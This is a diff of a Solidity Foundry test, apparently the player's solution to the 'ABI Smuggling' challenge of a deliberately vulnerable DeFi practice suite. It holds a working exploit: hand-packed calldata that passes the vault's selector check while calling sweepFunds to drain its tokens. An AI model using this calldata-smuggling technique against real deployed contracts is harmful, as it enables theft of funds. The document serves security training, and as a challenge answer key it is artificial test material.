@@ -3,6 +3,7 @@
 pragma solidity ^0.8.0;
 
 import {Test, console} from "forge-std/Test.sol";
+import {IERC20} from "@openzeppelin/contracts/token/ERC20/IERC20.sol";
 import {DamnValuableToken} from "../../src/DamnValuableToken.sol";
 import {SelfAuthorizedVault, AuthorizedExecutor, IERC20} from "../../src/abi-smuggling/SelfAuthorizedVault.sol";
 
@@ -73,7 +74,25 @@ contract ABISmugglingChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_abiSmuggling() public checkSolvedByPlayer {
-        
+        bytes memory sweepFundsCalldata = abi.encodeWithSelector(
+            vault.sweepFunds.selector,
+            recovery,
+            IERC20(address(token))
+        );
+
+        bytes memory payload = abi.encodePacked(
+            vault.execute.selector,
+            bytes32(uint256(uint160(address(vault)))),
+            uint256(0x80),
+            uint256(0),
+            bytes4(0xd9caed12),
+            bytes28(0),
+            uint256(sweepFundsCalldata.length),
+            sweepFundsCalldata
+        );
+
+        (bool success, ) = address(vault).call(payload);
+        require(success, "smuggling failed");
     }
 
     /**
